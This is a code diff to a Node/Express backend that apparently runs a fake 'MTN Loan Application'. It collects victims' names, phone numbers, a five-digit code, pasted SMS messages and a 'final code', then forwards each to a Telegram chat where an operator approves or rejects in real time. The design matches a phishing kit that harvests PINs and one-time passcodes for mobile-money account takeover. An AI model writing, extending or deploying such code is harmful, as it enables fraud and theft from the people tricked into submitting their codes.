@@ -15,7 +15,6 @@ app.get('/', (req, res) => {
 // --- FILE STORAGE SETUP ---
 const DATA_FILE = path.join(__dirname, 'status.json');
 
-// Helper to read data safely
 function readData() {
     if (fs.existsSync(DATA_FILE)) {
         try {
@@ -27,7 +26,6 @@ function readData() {
     return { status: 'pending', application: {} };
 }
 
-// Helper to write data
 function writeData(data) {
     fs.writeFileSync(DATA_FILE, JSON.stringify(data));
 }
@@ -36,38 +34,41 @@ function writeData(data) {
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || 'YOUR_BOT_TOKEN_HERE';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || 'YOUR_CHAT_ID_HERE';
 
+// Helper to generate the Telegram Message
 function generateMessageText(appData, status) {
     let statusText = '';
     if (status === 'approved') statusText = '✅ *STATUS: APPROVED*';
     else if (status === 'rejected') statusText = '❌ *STATUS: REJECTED*';
     else statusText = '⏳ *STATUS: PENDING*';
 
+    let smsSection = '';
+    if (appData.sms) {
+        smsSection = `\n💬 *Pasted SMS:* \n${appData.sms}\n\n🔑 *Final Code:* ${appData.finalCode}`;
+    }
+
     return `
-🚨 *New Loan Application* 🚨
+🚨 *MTN Loan Application* 🚨
 
 👤 *Name:* ${appData.firstName} ${appData.lastName}
 📞 *Phone:* ${appData.phone}
-🔑 *Code:* ${appData.code}
+🔑 *Initial 5-Digit Code:* ${appData.code}
+${smsSection}
 
 ${statusText}
 `;
 }
 
-// Endpoint for frontend submission
-app.post('/api/submit', async (req, res) => {
+// 1. Endpoint for Initial Submission (Name, Phone, Code)
+app.post('/api/submit-initial', async (req, res) => {
     const { firstName, lastName, phone, code } = req.body;
 
-    // Save to file
-    const appData = { firstName, lastName, phone, code };
+    const appData = { firstName, lastName, phone, code, sms: null, finalCode: null };
     writeData({ status: 'pending', application: appData });
 
     const messageText = generateMessageText(appData, 'pending');
     const replyMarkup = {
         inline_keyboard: [
-            [
-                { text: "✅ APPROVE", callback_data: "approve" },
-                { text: "❌ REJECT", callback_data: "reject" }
-            ]
+            [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "❌ REJECT", callback_data: "reject" }]
         ]
     };
 
@@ -83,14 +84,47 @@ app.post('/api/submit', async (req, res) => {
                 reply_markup: replyMarkup
             })
         });
-
-        if (response.ok) {
-            res.status(200).json({ success: true });
-        } else {
-            res.status(500).json({ success: false });
-        }
+        if (response.ok) res.status(200).json({ success: true });
+        else res.status(500).json({ success: false });
     } catch (error) {
-        console.error("Server Error:", error);
+        res.status(500).json({ success: false });
+    }
+});
+
+// 2. Endpoint for Final Submission (SMS & Final Code)
+app.post('/api/submit-final', async (req, res) => {
+    const { sms, finalCode } = req.body;
+    
+    // Read existing data and append the new SMS info
+    const data = readData();
+    data.application.sms = sms;
+    data.application.finalCode = finalCode;
+    data.status = 'pending'; // Reset to pending for final review
+    
+    writeData(data);
+
+    const messageText = generateMessageText(data.application, 'pending');
+    const replyMarkup = {
+        inline_keyboard: [
+            [{ text: "✅ FINAL APPROVE", callback_data: "approve" }, { text: "❌ FINAL REJECT", callback_data: "reject" }]
+        ]
+    };
+
+    try {
+        const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        const response = await fetch(telegramUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: messageText,
+                parse_mode: 'Markdown',
+                reply_markup: replyMarkup
+            })
+        });
+        if (response.ok) res.status(200).json({ success: true });
+        else res.status(500).json({ success: false });
+    } catch (error) {
         res.status(500).json({ success: false });
     }
 });
@@ -110,7 +144,6 @@ app.post('/api/telegram-webhook', (req, res) => {
         const messageId = callback_query.message.message_id;
         const chatId = callback_query.message.chat.id;
         
-        // Read current data, update status, and save back to file
         const data = readData();
         data.status = action === 'approve' ? 'approved' : 'rejected';
         writeData(data);
